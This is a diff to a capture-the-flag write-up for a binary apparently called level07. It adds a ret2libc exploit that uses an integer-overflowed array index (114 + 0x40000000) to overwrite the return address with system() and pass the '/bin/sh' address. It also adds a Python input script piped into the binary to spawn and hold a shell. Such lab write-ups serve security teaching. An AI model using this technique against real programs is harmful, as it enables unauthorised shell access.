@@ -463,12 +463,26 @@ Address used:
 0xf7fd3b74
 ```
 
-#####COUNTINIOUE FROM HERE
 ## Sumaray
 
-So we want to write system() address at index 1073741824(114)
-At index 115 we don't care about next index which is space for return value ptr.
-At index 116 we give it the first parameter which is "bin/sh" string address.
+So we want to write system() address 4159090384 (0xf7e6aed0)  at index 1073741824(114 + 0x40000000)
+For index 115 we don't care about since that a space for return value.
+At index 116 we give system() the first parameter which is "bin/sh" address 4160568180(0xf7fd3b74).
+
+So we assemble the payload:
+``` bash
+(python -c 'import sys, time
+input_store = "store"
+input114_1 = "4159090384"
+input114_2 = "1073741938"
+input116_1 = "4160568180"
+input116_2 = "116"
+input_quit = "quit"
+for v in [input_store, input114_1, input114_2, input_store, input116_1, input116_2, input_quit]:
+    sys.stdout.write(v + "\n")
+    sys.stdout.flush()
+    time.sleep(0.5)'; cat) | ./level07
+```
 
 # Exploit
 
